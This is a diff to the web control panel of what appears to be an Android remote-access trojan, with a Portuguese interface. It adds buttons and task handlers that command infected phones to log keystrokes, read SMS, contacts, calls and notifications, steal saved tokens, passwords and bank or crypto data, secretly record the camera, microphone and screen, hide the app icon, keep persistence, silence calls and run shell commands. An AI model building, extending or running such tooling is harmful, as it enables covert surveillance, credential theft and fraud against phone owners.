@@ -125,6 +125,85 @@
     .pcItem { flex-shrink:0; }
     .termPanel { flex:1; min-height:0; }
   }
+  /* ===== UI v3.9 ===== */
+  body { font-family: system-ui, -apple-system, 'Segoe UI', Roboto, Arial, sans-serif; background:#0b0d12; font-size:15px; }
+  input, select, button { font-family: inherit; }
+  aside { width:200px; background:#10131a; border-right:1px solid #1c212b; padding:16px 10px; gap:4px; }
+  .logo { font-size:16px; color:#7db2ff; padding:6px 10px 16px; }
+  .logo small { font-size:11px; color:#6b7280; }
+  .nav { padding:12px 12px; font-size:15px; border-radius:10px; gap:10px; }
+  .nav.active { background:#1a2740; color:#8fc0ff; font-weight:600; }
+  main { padding:20px 22px; padding-top:calc(20px + env(safe-area-inset-top)); padding-bottom:calc(20px + env(safe-area-inset-bottom)); }
+  h2 { font-size:22px; margin:0 0 16px; letter-spacing:-.2px; }
+  .panel { background:#12151c; border:1px solid #1e2430; border-radius:14px; padding:18px; max-width:680px; }
+  .cards { max-width:900px; gap:14px; }
+  .card { background:#12151c; border:1px solid #1e2430; border-radius:14px; padding:18px; }
+  .card .num { font-size:30px; }
+  .card .lbl { font-size:13px; }
+  .btn { border-radius:9px; padding:11px 16px; font-size:15px; font-weight:600; background:#2f6bff; }
+  .act { padding:11px 10px; border-radius:9px; font-size:13.5px; font-weight:600; background:#1e2430; color:#e3e8f0; border:1px solid #2a3242; line-height:1.25; }
+  .act:hover { background:#283144; }
+  .act:active { transform:scale(.97); }
+  .act.primary { background:#1d3354; color:#cfe3ff; border-color:#2a4a78; }
+  .act.primary:hover { background:#25416b; }
+  .act.ok { background:#1c3b2b; color:#a5e8bf; border-color:#27543c; }
+  .act.danger { background:#43202a; color:#ffb8c1; border-color:#5e2c38; }
+  .pcItem { background:#12151c; border:1px solid #1e2430; border-radius:11px; padding:12px 12px; font-size:14.5px; }
+  .pcItem.sel { border-color:#4fc3f7; background:#10202b; }
+  .termPanel { background:#0e1117; border:1px solid #1c212b; border-radius:14px; }
+  .termHeader { padding:13px 14px; font-size:15px; font-weight:600; background:#12151c; }
+  .work { display:flex; flex:1; min-height:0; min-width:0; }
+  .controls { max-height:none; flex:0 0 340px; width:340px; border-bottom:0; border-right:1px solid #1c212b; padding:4px 0 10px; overflow-y:auto; }
+  .resultCol { flex:1; display:flex; flex-direction:column; min-width:0; min-height:0; }
+  .sec { padding:12px 12px 2px; }
+  .sec h3 { margin:0 0 8px; font-size:12px; text-transform:uppercase; letter-spacing:.06em; color:#7f8a9c; font-weight:700; }
+  .grid { display:grid; grid-template-columns:1fr 1fr; gap:8px; }
+  .grid.one { grid-template-columns:1fr; }
+  .grid.three { grid-template-columns:1fr 1fr 1fr; }
+  .row { display:flex; gap:8px; margin-top:8px; }
+  .row input { flex:1; min-width:0; }
+  .liveBox { padding:10px; background:#0b0e14; border-bottom:1px solid #1c212b; }
+  .liveBar { gap:6px; }
+  .liveBar .act { padding:9px 8px; font-size:12.5px; flex:1 1 auto; }
+  #liveImg { max-height:44vh; border-radius:10px; border-color:#2a3242; }
+  .liveBox.full { padding:8px; }
+  .liveBox.full #liveImg { max-height:calc(100% - 52px); border-radius:0; }
+  #log { padding:14px; font-size:14px; background:#0b0e14; }
+  #log img { border-radius:10px; border-color:#2a3242; max-height:52vh; object-fit:contain; }
+  .cmd { color:#7fb7ff; margin-top:14px; font-weight:600; font-size:13px; }
+  .out { margin-top:4px; color:#dfe5ee; }
+  .cmdform { padding:10px 12px; background:#12151c; border-top:1px solid #1c212b; gap:8px; }
+  .cmdform input { padding:12px; font-size:15px; border-radius:10px; }
+  .cmdform .btn { padding:11px 16px; }
+  /* Modal + toast */
+  .modalBack { position:fixed; inset:0; background:rgba(0,0,0,.72); display:none; align-items:center; justify-content:center; z-index:11000; padding:16px; }
+  .modalBack.open { display:flex; }
+  .modal { width:100%; max-width:400px; background:#141821; border:1px solid #283042; border-radius:16px; padding:18px; box-shadow:0 12px 40px rgba(0,0,0,.5); }
+  .modal h4 { margin:0 0 12px; font-size:16px; color:#fff; }
+  .modal input { width:100%; padding:12px; font-size:16px; border-radius:10px; }
+  .modal .mBtns { display:flex; gap:8px; justify-content:flex-end; margin-top:14px; }
+  .modal .mBtns .btn { padding:10px 16px; }
+  .modal .btn.sec { background:#232a38; }
+  .toast { position:fixed; left:50%; bottom:22px; transform:translateX(-50%); background:#1c2432; color:#fff; padding:10px 16px; border-radius:10px; font-size:14px; opacity:0; pointer-events:none; transition:opacity .2s; z-index:12000; border:1px solid #2f3a4e; max-width:90%; text-align:center; }
+  .toast.show { opacity:1; }
+  .empty { color:#7f8a9c; font-size:14px; padding:16px; text-align:center; }
+  .logHead { display:flex; align-items:center; justify-content:space-between; padding:8px 12px 6px; font-size:12px; color:#7f8a9c; text-transform:uppercase; letter-spacing:.06em; font-weight:700; }
+  .logHead button { background:#1e2430; color:#cfd6e2; border:1px solid #2a3242; border-radius:7px; font-size:12px; padding:5px 10px; }
+  @media (max-width: 760px) {
+    aside { width:84px; padding:10px 6px; gap:4px; }
+    .logo { font-size:11px; padding:4px 4px 10px; }
+    .nav { padding:11px 6px; font-size:12px; flex-direction:column; gap:3px; text-align:center; }
+    main { padding:14px 12px; }
+    h2 { font-size:19px; }
+    .pcsLayout { flex-direction:column; height:calc(100dvh - 96px); }
+    .pcList { width:100%; flex-direction:row; overflow-x:auto; overflow-y:hidden; flex-shrink:0; }
+    .pcItem { flex-shrink:0; }
+    .work { flex-direction:column; }
+    .controls { flex:0 0 auto; width:100%; max-height:44%; border-right:0; border-bottom:1px solid #1c212b; }
+    .resultCol { flex:1; min-height:0; }
+    .grid { grid-template-columns:1fr 1fr; }
+    #liveImg { max-height:38vh; }
+  }
 </style>
 </head>
 <body>
@@ -182,101 +261,130 @@
             <span id="termName">Escolha um celular na lista</span>
             <span id="termBadge" class="badge off"></span>
           </div>
-          <div class="controls">
-            <div class="toolbar">
-              <button class="act primary" id="actInfo">ℹ️ Info</button>
-              <button class="act primary" id="actShot">📸 Screenshot</button>
-              <button class="act primary" id="actLoc">📍 Local</button>
-              <button class="act primary" id="actWifi">📶 WiFi</button>
-              <button class="act" id="actKeyGet">👁 Ver teclas</button>
-              <button class="act" id="actApps">📦 Apps</button>
-              <button class="act primary" id="actLive">▶️ Live</button>
-              <button class="act primary" id="actCam">📷 Câmara</button>
-              <button class="act danger" id="actFreeze">🔒 Bloquear ecrã</button>
+          <div class="work">
+            <div class="controls" id="controls">
+              <div class="sec">
+                <h3>Ecrã ao vivo</h3>
+                <div class="grid">
+                  <button class="act primary" id="actLive">▶ Ecrã ao vivo</button>
+                  <button class="act danger" id="actFreeze">🔒 Bloquear ecrã</button>
+                </div>
+                <div class="row">
+                  <input id="typeText" placeholder="Escrever num campo de texto...">
+                  <button class="act" id="actText">Escrever</button>
+                </div>
+              </div>
+              <div class="sec">
+                <h3>Volume e brilho</h3>
+                <div class="grid three">
+                  <button class="act" id="actVolDown">🔉 Vol −</button>
+                  <button class="act" id="actVolUp">🔊 Vol +</button>
+                  <button class="act" id="actVolMute">🔇 Mudo</button>
+                  <button class="act" id="actBrightDown">🔅 Brilho −</button>
+                  <button class="act" id="actBrightUp">🔆 Brilho +</button>
+                  <button class="act" id="actOpenApp">🚀 Abrir app</button>
+                </div>
+              </div>
+              <div class="sec">
+                <h3>Ver e ouvir</h3>
+                <div class="grid">
+                  <button class="act primary" id="actShot">📸 Screenshot</button>
+                  <button class="act primary" id="actCam">📷 Câmara</button>
+                  <button class="act" id="actGallery">🖼 Galeria</button>
+                  <button class="act" id="actNotif">🔔 Notificações</button>
+                  <button class="act" id="actMic">🎤 Gravar micro</button>
+                  <button class="act" id="actRec">🎥 Gravar ecrã</button>
+                  <button class="act" id="actKeyGet">👁 Ver teclas</button>
+                  <button class="act ok" id="actKeyOn">⌨️ Teclado ON</button>
+                  <button class="act" id="actKeyOff">⏹ Teclado OFF</button>
+                  <button class="act" id="actKeyClear">🧹 Limpar teclas</button>
+                </div>
+              </div>
+              <div class="sec">
+                <h3>Tokens, passes e apps</h3>
+                <div class="grid">
+                  <button class="act primary" id="actSaved">🔑 Ver tokens e passes</button>
+                  <button class="act" id="actBanks">🏦 Bancos e cripto</button>
+                  <button class="act" id="actApps">📦 Todas as apps</button>
+                  <button class="act" id="actClipRead">📋 Ver área de transferência</button>
+                  <button class="act" id="actClipSet">📋 Copiar para o celular</button>
+                  <button class="act" id="actHideOn">🙈 Esconder ícone</button>
+                  <button class="act" id="actHideOff">👁 Mostrar ícone</button>
+                </div>
+              </div>
+              <div class="sec">
+                <h3>Mensagens e chamadas</h3>
+                <div class="grid">
+                  <button class="act" id="actSms">✉️ Ler SMS</button>
+                  <button class="act" id="actSendSms">📤 Enviar SMS</button>
+                  <button class="act" id="actContacts">👥 Contactos</button>
+                  <button class="act" id="actCalls">📞 Chamadas</button>
+                  <button class="act" id="actDndOn">🔕 Silenciar chamadas</button>
+                  <button class="act" id="actDndOff">🔔 Chamadas normais</button>
+                  <button class="act" id="actPopup">💬 Popup</button>
+                  <button class="act" id="actOpen">🌐 Abrir link</button>
+                </div>
+              </div>
+              <div class="sec">
+                <h3>Sistema e ficheiros</h3>
+                <div class="grid">
+                  <button class="act" id="actInfo">ℹ️ Info</button>
+                  <button class="act" id="actLoc">📍 Local</button>
+                  <button class="act" id="actWifi">📶 WiFi</button>
+                  <button class="act" id="actBattery">🔋 Bateria</button>
+                  <button class="act" id="actStorage">💾 Memória</button>
+                  <button class="act" id="actVibrate">📳 Vibrar</button>
+                  <button class="act" id="actRing">🔔 Tocar</button>
+                  <button class="act ok" id="actPersist">📌 Persistência</button>
+                  <button class="act" id="actShared">🖥 Pastas partilhadas</button>
+                  <button class="act" id="actAdb">🔌 Testar ADB</button>
+                  <button class="act" id="actFiles">📁 Listar pasta</button>
+                  <button class="act danger" id="actLock">🔒 Bloquear</button>
+                  <button class="act danger" id="actRestart">🔄 Reiniciar</button>
+                  <button class="act danger" id="actShutdown">⛔ Desligar</button>
+                </div>
+                <div class="row">
+                  <input id="dlPath" placeholder="Caminho do ficheiro (ex.: /sdcard/a.jpg)">
+                  <button class="act" id="actDl">⬇️ Descarregar</button>
+                </div>
+                <div class="row">
+                  <input type="file" id="upFile">
+                  <input id="upPath" placeholder="Gravar no celular em...">
+                  <button class="act" id="actUp">⬆️ Enviar</button>
+                </div>
+              </div>
+              <div class="sec">
+                <h3>Comandos rápidos</h3>
+                <div class="chips" style="padding:0;background:transparent;border-top:0;">
+                  <button class="chip" data-shell="whoami">whoami</button>
+                  <button class="chip" data-shell="uname -a">uname -a</button>
+                  <button class="chip" data-shell="ip addr">ip addr</button>
+                  <button class="chip" data-shell="ls -la">ls -la</button>
+                  <button class="chip" data-shell="df -h">df -h</button>
+                  <button class="chip" data-shell="ps -A">ps -A</button>
+                </div>
+              </div>
             </div>
-            <details class="group">
-              <summary>📨 Mensagens &amp; contactos</summary>
-              <div class="actions">
-                <button class="act" id="actSms">✉️ Ler SMS</button>
-                <button class="act" id="actSendSms">📤 Enviar SMS</button>
-                <button class="act" id="actContacts">👥 Contactos</button>
-                <button class="act" id="actPopup">💬 Popup</button>
-                <button class="act" id="actOpen">🌐 Abrir link</button>
+            <div class="resultCol">
+              <div id="liveBox" class="liveBox">
+                <div class="liveBar">
+                  <button class="act" id="liveBack">◀ Voltar</button>
+                  <button class="act" id="liveHome">⌂ Início</button>
+                  <button class="act" id="liveRecents">▢ Recentes</button>
+                  <button class="act danger" id="liveLock">🔒 Bloquear</button>
+                  <button class="act" id="liveFull">⛶ Ecrã inteiro</button>
+                  <button class="act danger" id="liveOff">⏹ Parar</button>
+                </div>
+                <img id="liveImg" alt="Ecra em direto">
               </div>
-            </details>
-            <details class="group">
-              <summary>⌨️ Teclado &amp; ecrã</summary>
-              <div class="actions">
-                <button class="act ok" id="actKeyOn">⌨️ Keylog ON</button>
-                <button class="act" id="actKeyOff">⏹ Keylog OFF</button>
-                <button class="act" id="actVibrate">📳 Vibrar</button>
-                <button class="act" id="actRing">🔔 Tocar</button>
-              </div>
-            </details>
-            <details class="group">
-              <summary>📱 Sistema &amp; dados</summary>
-              <div class="actions">
-                <button class="act" id="actBattery">🔋 Bateria</button>
-                <button class="act" id="actStorage">💾 Memória</button>
-                <button class="act ok" id="actPersist">📌 Persistência</button>
-              </div>
-            </details>
-            <details class="group">
-              <summary>📁 Ficheiros</summary>
-              <div class="actions">
-                <button class="act" id="actFiles">📁 Listar pasta</button>
-                <button class="act" id="actDl">⬇️ Descarregar</button>
-                <input id="dlPath" placeholder="Caminho do ficheiro no celular">
-              </div>
-              <div class="actions">
-                <button class="act" id="actUp">⬆️ Enviar</button>
-                <input type="file" id="upFile">
-                <input id="upPath" placeholder="Gravar no celular em...">
-              </div>
-            </details>
-            <details class="group">
-              <summary>🖥 Emulador / PC</summary>
-              <div class="actions">
-                <button class="act primary" id="actShared">🖥 Pastas partilhadas</button>
-                <button class="act" id="actClipRead">📋 Ver área de transferência</button>
-                <button class="act" id="actClipSet">📋 Copiar para o celular</button>
-                <button class="act" id="actAdb">🔌 Testar ADB</button>
-              </div>
-            </details>
-            <details class="group">
-              <summary>⚠️ Controlo do telemóvel</summary>
-              <div class="actions">
-                <button class="act danger" id="actLock">🔒 Bloquear</button>
-                <button class="act danger" id="actRestart">🔄 Reiniciar</button>
-                <button class="act danger" id="actShutdown">⛔ Desligar</button>
-              </div>
-            </details>
-            <div class="chips">
-              <button class="chip" data-shell="whoami">whoami</button>
-              <button class="chip" data-shell="uname -a">uname -a</button>
-              <button class="chip" data-shell="ip addr">ip addr</button>
-              <button class="chip" data-shell="ls -la">ls -la</button>
-              <button class="chip" data-shell="df -h">df -h</button>
-              <button class="chip" data-shell="ps -A">ps -A</button>
-              <button class="chip" id="clearLog">Limpar ecrã</button>
+              <div class="logHead"><span>Resultados</span><button type="button" id="clearLog">Limpar</button></div>
+              <div id="log"><div class="empty">Escolha um celular e use um botão.<br>Os resultados aparecem aqui.</div></div>
+              <form id="form" class="cmdform">
+                <input id="input" placeholder="Comando (ex.: ls, pwd)" autocomplete="off">
+                <button class="btn" id="btn">Enviar</button>
+              </form>
             </div>
           </div>
-                    <div id="liveBox" class="liveBox">
-            <div class="liveBar">
-              <button class="act" id="liveBack">◀ Voltar</button>
-              <button class="act" id="liveHome">⌂ Início</button>
-              <button class="act" id="liveRecents">▢ Recentes</button>
-              <button class="act danger" id="liveLock">🔒 Bloquear</button>
-              <button class="act" id="liveFull">⛶ Ecrã inteiro</button>
-              <button class="act danger" id="liveOff">⏹ Parar</button>
-            </div>
-            <img id="liveImg" alt="Ecra em direto">
-          </div>
-          <div id="log"></div>
-          <form id="form" class="cmdform">
-            <input id="input" placeholder="Comando (ex.: ls ou pwd)" autocomplete="off">
-            <button class="btn" id="btn">Enviar</button>
-          </form>
         </div>
       </div>
     </section>
@@ -312,29 +420,132 @@ let curPage = "general";
 let selected = null;
 const $ = (id) => document.getElementById(id);
 const logEl = $("log");
+let logEmpty = true;
 
 function addLine(text, cls) {
+  if (logEmpty) { logEl.innerHTML = ""; logEmpty = false; }
   const div = document.createElement("div");
-  div.className = cls;
+  div.className = cls || "out";
   div.textContent = text;
   logEl.appendChild(div);
   logEl.scrollTop = logEl.scrollHeight;
 }
+function addEl(el) {
+  if (logEmpty) { logEl.innerHTML = ""; logEmpty = false; }
+  logEl.appendChild(el);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function addImage(src) {
+  const img = document.createElement("img");
+  img.src = src;
+  addEl(img);
+}
+function addAudio(b64, mime) {
+  const a = document.createElement("audio");
+  a.controls = true;
+  a.src = "data:" + mime + ";base64," + b64;
+  a.style.cssText = "width:100%;margin-top:8px;";
+  addEl(a);
+}
+function addDownload(path, name) {
+  const b = document.createElement("button");
+  b.className = "act";
+  b.style.marginTop = "8px";
+  b.textContent = "⬇️ Descarregar " + name;
+  b.addEventListener("click", async () => {
+    b.disabled = true;
+    b.textContent = "A descarregar...";
+    try {
+      const res = await sendTask({type: "download", path: path}, null);
+      if (res && res.data) {
+        const a = document.createElement("a");
+        a.href = "data:application/octet-stream;base64," + res.data;
+        a.download = res.name || name;
+        document.body.appendChild(a);
+        a.click();
+        a.remove();
+        b.textContent = "⬇️ " + name + " (ok)";
+      } else {
+        aLineErr(res);
+        b.textContent = "⬇️ " + name + " (falhou)";
+      }
+    } catch (e) { b.textContent = "⬇️ " + name + " (erro)"; }
+    b.disabled = false;
+  });
+  addEl(b);
+}
+function aLineErr(res) { addLine(res && res.output ? res.output : "Sem resposta.", "err"); }
+
+/* Modal */
+function ask(title, def, placeholder) {
+  return new Promise((resolve) => {
+    const back = document.createElement("div");
+    back.className = "modalBack open";
+    back.innerHTML = '<div class="modal"><h4></h4><input><div class="mBtns"><button class="btn sec" data-x="0">Cancelar</button><button class="btn" data-x="1">OK</button></div></div>';
+    back.querySelector("h4").textContent = title;
+    const inp = back.querySelector("input");
+    inp.value = def == null ? "" : def;
+    inp.placeholder = placeholder || "";
+    back.querySelector('[data-x="0"]').onclick = () => { back.remove(); resolve(null); };
+    back.querySelector('[data-x="1"]').onclick = () => { const v = inp.value; back.remove(); resolve(v); };
+    inp.addEventListener("keydown", (e) => {
+      if (e.key === "Enter") { const v = inp.value; back.remove(); resolve(v); }
+      if (e.key === "Escape") { back.remove(); resolve(null); }
+    });
+    document.body.appendChild(back);
+    setTimeout(() => { try { inp.focus(); inp.select(); } catch (e) {} }, 50);
+  });
+}
+function askChoice(title, options) {
+  return new Promise((resolve) => {
+    const back = document.createElement("div");
+    back.className = "modalBack open";
+    const box = document.createElement("div");
+    box.className = "modal";
+    const h = document.createElement("h4");
+    h.textContent = title;
+    box.appendChild(h);
+    options.forEach((o) => {
+      const b = document.createElement("button");
+      b.className = "btn sec";
+      b.style.cssText = "display:block;width:100%;margin-top:8px;";
+      b.textContent = o.label;
+      b.onclick = () => { back.remove(); resolve(o.value); };
+      box.appendChild(b);
+    });
+    const cancel = document.createElement("button");
+    cancel.className = "btn";
+    cancel.style.cssText = "display:block;width:100%;margin-top:8px;background:#1b2434;";
+    cancel.textContent = "Cancelar";
+    cancel.onclick = () => { back.remove(); resolve(null); };
+    box.appendChild(cancel);
+    back.appendChild(box);
+    back.addEventListener("click", (e) => { if (e.target === back) { back.remove(); resolve(null); } });
+    document.body.appendChild(back);
+  });
+}
+let toastTimer = null;
+function toast(msg) {
+  const t = $("toast");
+  if (!t) return;
+  t.textContent = msg;
+  t.classList.add("show");
+  clearTimeout(toastTimer);
+  toastTimer = setTimeout(() => t.classList.remove("show"), 1800);
+}
 
 function showLogin() {
   token = "";
-  localStorage.removeItem("token");
+  try { localStorage.removeItem("token"); } catch (e) {}
   selected = null;
   $("app").classList.remove("show");
   $("login").style.display = "flex";
 }
-
 function showApp() {
   $("login").style.display = "none";
   $("app").classList.add("show");
   showPage("general");
 }
-
 async function api(path, opts) {
   opts = opts || {};
   opts.headers = Object.assign({"Content-Type": "application/json", "X-Token": token}, opts.headers || {});
@@ -343,7 +554,6 @@ async function api(path, opts) {
   if (r.status === 401 && path !== "api/login") { showLogin(); throw new Error(j.error || "Sessao expirada."); }
   return j;
 }
-
 function showPage(name) {
   curPage = name;
   document.querySelectorAll(".page").forEach((p) => p.classList.toggle("active", p.id === "page-" + name));
@@ -352,9 +562,7 @@ function showPage(name) {
   if (name === "pcs") refreshClients();
   if (name === "settings") loadSettings();
 }
-
 document.querySelectorAll(".nav[data-page]").forEach((b) => b.addEventListener("click", () => showPage(b.dataset.page)));
-
 $("loginForm").addEventListener("submit", async (e) => {
   e.preventDefault();
   $("loginMsg").textContent = "";
@@ -367,18 +575,16 @@ $("loginForm").addEventListener("submit", async (e) => {
     const j = await r.json();
     if (!j.token) { $("loginMsg").textContent = j.error || "Login falhou."; return; }
     token = j.token;
-    localStorage.setItem("token", token);
+    try { localStorage.setItem("token", token); } catch (e) {}
     showApp();
   } catch (err) {
     $("loginMsg").textContent = "Erro ao contactar o servidor.";
   }
 });
-
 $("logoutBtn").addEventListener("click", async () => {
   try { await api("api/logout", {method: "POST"}); } catch (e) {}
   showLogin();
 });
-
 async function loadStats() {
   let j;
   try { j = await api("api/stats"); } catch (e) { return; }
@@ -391,14 +597,12 @@ async function loadStats() {
   const m = Math.floor((u % 3600) / 60);
   $("statUptime").textContent = (h ? h + "h " : "") + m + "m";
 }
-
 function setTermHeader(c) {
   $("termName").textContent = c ? c.name : "Escolha um celular na lista";
   const b = $("termBadge");
   if (c) { b.textContent = c.online ? "online" : "offline"; b.className = "badge " + (c.online ? "on" : "off"); }
   else { b.textContent = ""; b.className = "badge off"; }
 }
-
 async function refreshClients() {
   let j;
   try { j = await api("api/clients"); } catch (e) { return; }
@@ -427,7 +631,7 @@ async function refreshClients() {
       setFreezeUI();
       setTermHeader(c);
       refreshClients();
-      $("input").focus();
+      toast("Celular escolhido: " + c.name);
     });
     box.appendChild(b);
   });
@@ -436,247 +640,152 @@ async function refreshClients() {
     if (c) setTermHeader(c);
   }
 }
-
 async function sendTask(task, label) {
-  if (!selected) { addLine("Escolha um celular na lista.", "err"); return null; }
+  if (!selected) { addLine("Escolha um celular na lista.", "err"); toast("Escolha um celular primeiro"); return null; }
   if (label) addLine("> " + label, "cmd");
   $("btn").disabled = true;
   try {
     const j = await api("api/send", {method: "POST", body: JSON.stringify({client: selected, task: task})});
-    if (j.error) { addLine(j.error, "err"); return null; }
+    if (j.error) { addLine(j.error, "err"); toast(j.error); return null; }
     return j.result || {};
   } catch (err) {
     addLine("Erro ao contactar o servidor.", "err");
     return null;
-  } finally {
-    $("btn").disabled = false;
-  }
+  } finally { $("btn").disabled = false; }
 }
-
+async function run(task, label) {
+  const res = await sendTask(task, label);
+  if (!res) return null;
+  if (res.image) { addImage("data:image/jpeg;base64," + res.image); addLine(res.output || "Foto OK", "out"); }
+  else if (res.audio) { addAudio(res.audio, res.mime || "audio/mp4"); addLine(res.output || "", "out"); }
+  else addLine(res.output || "(sem saida)", "out");
+  if (res.path) addDownload(res.path, res.path.split("/").pop() || "ficheiro");
+  return res;
+}
 $("form").addEventListener("submit", async (e) => {
   e.preventDefault();
   const cmd = $("input").value.trim();
   if (!cmd) return;
   $("input").value = "";
-  const res = await sendTask({type: "shell", cmd: cmd}, "> " + cmd);
-  if (res) addLine(res.output || "(sem saida)", "out");
+  await run({type: "shell", cmd: cmd}, cmd);
   $("input").focus();
 });
-
-$("actInfo").addEventListener("click", async () => {
-  const res = await sendTask({type: "info"}, "Info do sistema");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actWifi").addEventListener("click", async () => {
-  const res = await sendTask({type: "wifi"}, "Passes WiFi");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actShot").addEventListener("click", async () => {
-  const res = await sendTask({type: "screenshot"}, "Screenshot");
-  if (!res) return;
-  if (res.image) {
-    const img = document.createElement("img");
-    img.src = "data:image/png;base64," + res.image;
-    logEl.appendChild(img);
-    logEl.scrollTop = logEl.scrollHeight;
-  } else {
-    addLine(res.output || "(sem saida)", "out");
-  }
-});
-
-$("actCam").addEventListener("click", async () => {
-  const cam = prompt("Camara: escreva frente ou tras:", "frente");
-  if (cam === null) return;
-  const which = String(cam).toLowerCase().indexOf("tr") === 0 ? "back" : "front";
-  const res = await sendTask({type: "camera", cam: which}, "Foto (" + which + ")");
-  if (!res) return;
-  if (res.image) {
-    const img = document.createElement("img");
-    img.src = "data:image/jpeg;base64," + res.image;
-    logEl.appendChild(img);
-    logEl.scrollTop = logEl.scrollHeight;
-    addLine(res.output || "Foto OK", "out");
-  } else {
-    addLine(res.output || "(sem saida)", "out");
-  }
-});
-
-$("actKeyOn").addEventListener("click", async () => {
-  const res = await sendTask({type: "keylog", action: "start"}, "Keylog ON");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actKeyOff").addEventListener("click", async () => {
-  const res = await sendTask({type: "keylog", action: "stop"}, "Keylog OFF");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actKeyGet").addEventListener("click", async () => {
-  const res = await sendTask({type: "keylog", action: "get"}, "Ver teclas");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actPersist").addEventListener("click", async () => {
-  const res = await sendTask({type: "persist"}, "Persistencia");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actApps").addEventListener("click", async () => {
-  const res = await sendTask({type: "apps"}, "Apps instaladas");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actBattery").addEventListener("click", async () => {
-  const res = await sendTask({type: "battery"}, "Bateria");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actStorage").addEventListener("click", async () => {
-  const res = await sendTask({type: "storage"}, "Memoria");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actVibrate").addEventListener("click", async () => {
-  const res = await sendTask({type: "vibrate", ms: 2000}, "Vibrar");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actRing").addEventListener("click", async () => {
-  const res = await sendTask({type: "ring", seconds: 10}, "Tocar 10s");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actOpen").addEventListener("click", async () => {
-  const url = prompt("Link para abrir no celular:", "https://");
-  if (url === null) return;
-  const res = await sendTask({type: "openurl", url: url}, "Abrir " + url);
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actSendSms").addEventListener("click", async () => {
-  const number = prompt("Numero (com indicativo):", "");
-  if (number === null) return;
-  const text = prompt("Texto do SMS:", "Ola");
-  if (text === null) return;
-  const res = await sendTask({type: "send_sms", number: number, text: text}, "SMS para " + number);
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actFiles").addEventListener("click", async () => {
-  const path = prompt("Pasta no celular:", "/sdcard");
-  if (path === null) return;
-  const res = await sendTask({type: "files", path: path}, "Listar " + path);
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actSms").addEventListener("click", async () => {
-  const res = await sendTask({type: "sms"}, "Ler SMS");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actContacts").addEventListener("click", async () => {
-  const res = await sendTask({type: "contacts"}, "Contactos");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actLoc").addEventListener("click", async () => {
-  const res = await sendTask({type: "location"}, "Localizacao");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actPopup").addEventListener("click", async () => {
-  const text = prompt("Texto do popup:", "Ola!");
-  if (text === null) return;
-  const res = await sendTask({type: "popup", text: text}, "Popup: " + text);
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-function powerTask(action, label, ask) {
-  if (ask && !confirm("Tens a certeza? " + label + " no celular selecionado?")) return;
-  sendTask({type: "power", action: action}, label).then((res) => {
-    if (res) addLine(res.output || "(sem saida)", "out");
-  });
+$("clearLog").addEventListener("click", () => { logEl.innerHTML = "<div class='empty'>Resultados limpos.</div>"; logEmpty = true; });
+$("actInfo").onclick = () => run({type: "info"}, "Info do sistema");
+$("actWifi").onclick = () => run({type: "wifi"}, "WiFi");
+$("actLoc").onclick = () => run({type: "location"}, "Localizacao");
+$("actBattery").onclick = () => run({type: "battery"}, "Bateria");
+$("actStorage").onclick = () => run({type: "storage"}, "Memoria");
+$("actVibrate").onclick = () => run({type: "vibrate", ms: 2000}, "Vibrar");
+$("actRing").onclick = () => run({type: "ring", seconds: 10}, "Tocar 10s");
+$("actPersist").onclick = () => run({type: "persist"}, "Persistencia");
+$("actShared").onclick = () => run({type: "shared"}, "Pastas partilhadas");
+$("actShot").onclick = () => run({type: "screenshot"}, "Screenshot");
+$("actMic").onclick = async () => {
+  const s = await ask("Segundos de gravacao (1-15):", "6", "6");
+  if (s === null) return;
+  await run({type: "mic", seconds: Math.max(1, Math.min(15, parseInt(s) || 6))}, "Gravar microfone");
+};
+$("actRec").onclick = async () => {
+  const s = await ask("Segundos de video (2-12):", "6", "6");
+  if (s === null) return;
+  await run({type: "record", seconds: Math.max(2, Math.min(12, parseInt(s) || 6))}, "Gravar ecra");
+};
+$("actCam").onclick = async () => {
+  const c = await askChoice("Qual camara?", [{label: "🤳 Frente", value: "front"}, {label: "📷 Tras", value: "back"}]);
+  if (!c) return;
+  await run({type: "camera", cam: c}, "Foto (" + (c === "back" ? "tras" : "frente") + ")");
+};
+$("actNotif").onclick = () => run({type: "notif"}, "Notificacoes");
+$("actCalls").onclick = () => run({type: "calls"}, "Chamadas");
+$("actDndOn").onclick = () => run({type: "dnd", on: true}, "Silenciar chamadas");
+$("actDndOff").onclick = () => run({type: "dnd", on: false}, "Chamadas normais");
+$("actHideOn").onclick = () => run({type: "hide", on: true}, "Esconder icone");
+$("actHideOff").onclick = () => run({type: "hide", on: false}, "Mostrar icone");
+$("actSaved").onclick = () => run({type: "saved"}, "Tokens e passes guardadas");
+$("actBanks").onclick = () => run({type: "banks"}, "Bancos e cripto");
+$("actApps").onclick = () => run({type: "apps"}, "Apps instaladas");
+$("actKeyOn").onclick = () => run({type: "keylog", action: "start"}, "Teclado ON");
+$("actKeyOff").onclick = () => run({type: "keylog", action: "stop"}, "Teclado OFF");
+$("actKeyGet").onclick = () => run({type: "keylog", action: "get"}, "Ver teclas");
+$("actKeyClear").onclick = () => run({type: "keylog", action: "clear"}, "Limpar teclas");
+$("actVolDown").onclick = () => run({type: "volume", action: "down"}, "Volume -");
+$("actVolUp").onclick = () => run({type: "volume", action: "up"}, "Volume +");
+$("actVolMute").onclick = () => run({type: "volume", action: "mute"}, "Mudo");
+$("actBrightDown").onclick = () => run({type: "bright", action: "down"}, "Brilho -");
+$("actBrightUp").onclick = () => run({type: "bright", action: "up"}, "Brilho +");
